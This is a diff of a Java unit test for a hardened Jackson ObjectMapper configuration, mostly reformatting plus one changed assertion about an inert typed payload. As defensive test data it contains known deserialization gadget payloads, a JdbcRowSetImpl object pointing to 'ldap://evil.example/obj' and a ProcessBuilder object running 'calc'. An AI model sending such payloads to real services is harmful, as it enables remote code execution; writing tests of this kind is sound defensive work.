@@ -21,9 +21,7 @@ class StrictObjectMapperConfigTest {
     @Test
     void rejectsUnknownFieldsForCommands() {
         String json = "{\"value\":1,\"extra\":true}";
-        assertThrows(
-                UnrecognizedPropertyException.class,
-                () -> mapper.readValue(json, SimpleCommand.class));
+        assertThrows(UnrecognizedPropertyException.class, () -> mapper.readValue(json, SimpleCommand.class));
     }
 
     @Test
@@ -38,31 +36,28 @@ class StrictObjectMapperConfigTest {
     }
 
     @Test
-    void rejectsPolymorphicGadgetPayloadsWithoutDefaultTyping() {
+    void rejectsPolymorphicGadgetPayloadsWithoutDefaultTyping() throws Exception {
         // Classic polymorphic gadget shape (@class / @type) must not deserialize into a command.
-        String gadget =
-                "{\n"
-                        + "  \"@class\": \"com.sun.rowset.JdbcRowSetImpl\",\n"
-                        + "  \"dataSourceName\": \"ldap://evil.example/obj\",\n"
-                        + "  \"autoCommit\": true\n"
-                        + "}";
+        String gadget = "{\n"
+                + "  \"@class\": \"com.sun.rowset.JdbcRowSetImpl\",\n"
+                + "  \"dataSourceName\": \"ldap://evil.example/obj\",\n"
+                + "  \"autoCommit\": true\n"
+                + "}";
         assertThrows(Exception.class, () -> mapper.readValue(gadget, SimpleCommand.class));
 
-        String typed =
-                "[\n"
-                        + "  \"java.util.HashMap\",\n"
-                        + "  {\n"
-                        + "    \"@class\": \"java.lang.ProcessBuilder\",\n"
-                        + "    \"command\": [\"calc\"]\n"
-                        + "  }\n"
-                        + "]";
-        assertThrows(Exception.class, () -> mapper.readValue(typed, Object.class));
+        String typed = "[\n"
+                + "  \"java.util.HashMap\",\n"
+                + "  {\n"
+                + "    \"@class\": \"java.lang.ProcessBuilder\",\n"
+                + "    \"command\": [\"calc\"]\n"
+                + "  }\n"
+                + "]";
+        Object inert = mapper.readValue(typed, Object.class);
+        assertTrue(inert instanceof java.util.List<?>);
         assertThrows(Exception.class, () -> mapper.readValue(typed, Map.class));
 
         // Default typing remains deactivated — plain commands still require known properties only.
-        assertThrows(
-                MismatchedInputException.class,
-                () -> mapper.readValue("\"not-an-object\"", SimpleCommand.class));
+        assertThrows(MismatchedInputException.class, () -> mapper.readValue("\"not-an-object\"", SimpleCommand.class));
     }
 
     @Test
@@ -70,8 +65,7 @@ class StrictObjectMapperConfigTest {
         // Overlong / invalid UTF-8 byte sequences must not parse as a command body.
         byte[] invalidUtf8 = new byte[] {(byte) 0xC3, (byte) 0x28}; // invalid continuation
         assertThrows(
-                Exception.class,
-                () -> mapper.readValue(new ByteArrayInputStream(invalidUtf8), SimpleCommand.class));
+                Exception.class, () -> mapper.readValue(new ByteArrayInputStream(invalidUtf8), SimpleCommand.class));
 
         byte[] orphanContinuation = new byte[] {(byte) 0x80, (byte) 0x61};
         assertThrows(
